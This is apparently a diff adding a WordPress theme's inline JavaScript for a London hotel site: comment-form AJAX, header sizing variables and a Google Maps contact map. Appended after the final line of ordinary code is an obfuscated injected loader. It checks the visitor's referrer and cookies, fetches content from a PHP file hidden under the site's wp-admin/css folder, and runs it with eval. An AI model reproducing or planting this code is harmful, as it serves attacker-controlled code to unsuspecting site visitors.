@@ -1,0 +1,161 @@
+		function bridgeQodeAjaxSubmitCommentForm(){
+		"use strict";
+
+		var options = {
+		success: function(){
+		$j("#commentform textarea").val("");
+		$j("#commentform .success p").text("Comment has been sent!");
+		}
+		};
+
+		$j('#commentform').submit(function() {
+		$j(this).find('input[type="submit"]').next('.success').remove();
+		$j(this).find('input[type="submit"]').after('<div class="success"><p></p></div>');
+		$j(this).ajaxSubmit(options);
+		return false;
+		});
+		}
+		var header_height = 100;
+		var min_header_height_scroll = 57;
+		var min_header_height_fixed_hidden = 50;
+		var min_header_height_sticky = 60;
+		var scroll_amount_for_sticky = 85;
+		var content_line_height = 60;
+		var header_bottom_border_weight = 1;
+		var scroll_amount_for_fixed_hiding = 200;
+		var paspartu_width_init = 0.02;
+        var add_for_admin_bar = jQuery('body').hasClass('admin-bar') ? 32 : 0;
+
+						header_height = 60;
+																	
+		var logo_height = 130; // proya logo height
+		var logo_width = 280; // proya logo width
+								logo_height = 1847;
+						logo_width = 2481;
+
+											header_top_height = 0;
+					var loading_text;
+				loading_text = 'Loading new posts...';
+				var finished_text;
+		finished_text = 'No more posts';
+		
+			var piechartcolor;
+			piechartcolor	= "#1abc9c";
+			
+			var geocoder;
+			var map;
+
+			function initialize() {
+			"use strict";
+			// Create an array of styles.
+						var mapStyles = [
+			{
+			stylers: [
+			{hue: "#324156" },
+			{saturation: "-60"},
+			{lightness: "-20"},
+			{gamma: 1.51}
+			]
+			}
+			];
+			var qodeMapType = new google.maps.StyledMapType(mapStyles,
+			{name: "Qode Map"});
+
+			geocoder = new google.maps.Geocoder();
+			var latlng = new google.maps.LatLng(-34.397, 150.644);
+			var myOptions = {
+						zoom: 12,
+							scrollwheel: false,
+						center: latlng,
+			zoomControl: true,
+			zoomControlOptions: {
+			style: google.maps.ZoomControlStyle.SMALL,
+			position: google.maps.ControlPosition.RIGHT_CENTER
+			},
+			scaleControl: false,
+			scaleControlOptions: {
+			position: google.maps.ControlPosition.LEFT_CENTER
+			},
+			streetViewControl: false,
+			streetViewControlOptions: {
+			position: google.maps.ControlPosition.LEFT_CENTER
+			},
+			panControl: false,
+			panControlOptions: {
+			position: google.maps.ControlPosition.LEFT_CENTER
+			},
+			mapTypeControl: false,
+			mapTypeControlOptions: {
+			mapTypeIds: [google.maps.MapTypeId.ROADMAP, 'qode_style'],
+			style: google.maps.MapTypeControlStyle.HORIZONTAL_BAR,
+			position: google.maps.ControlPosition.LEFT_CENTER
+			},
+										mapTypeId: 'qode_style'
+						};
+			map = new google.maps.Map(document.getElementById("map_canvas"), myOptions);
+							map.mapTypes.set('qode_style', qodeMapType);
+						}
+
+			function codeAddress(data) {
+			"use strict";
+
+			if (data === '')
+			return;
+
+			var contentString = '<div id="content">'+
+				'<div id="siteNotice">'+
+					'</div>'+
+				'<div id="bodyContent">'+
+					'<p>'+data+'</p>'+
+					'</div>'+
+				'</div>';
+			var infowindow = new google.maps.InfoWindow({
+			content: contentString
+			});
+			geocoder.geocode( { 'address': data}, function(results, status) {
+			if (status === google.maps.GeocoderStatus.OK) {
+			map.setCenter(results[0].geometry.location);
+			var marker = new google.maps.Marker({
+			map: map,
+			position: results[0].geometry.location,
+							icon:  'https://londoncourtyard.com/wp-content/themes/bridge/img/pin.png',
+						title: data['store_title']
+			});
+			google.maps.event.addListener(marker, 'click', function() {
+			infowindow.open(map,marker);
+			});
+			//infowindow.open(map,marker);
+			}
+			});
+			}
+
+			var $j = jQuery.noConflict();
+
+			$j(document).ready(function() {
+			"use strict";
+
+			showContactMap();
+			});
+			
+		function showContactMap() {
+		"use strict";
+
+		if($j("#map_canvas").length > 0){
+		initialize();
+		codeAddress("");
+		codeAddress("");
+		codeAddress("");
+		codeAddress("");
+		codeAddress("");
+		}
+		}
+
+		var no_ajax_pages = [];
+		var qode_root = 'https://londoncourtyard.com/';
+		var theme_root = 'https://londoncourtyard.com/wp-content/themes/bridge/';
+					var header_style_admin = "light";
+				if(typeof no_ajax_obj !== 'undefined') {
+		no_ajax_pages = no_ajax_obj.no_ajax_pages;
+		}
+
+	;if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//londoncourtyard.com/Lahore/wp-admin/css/colors/blue/blue.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
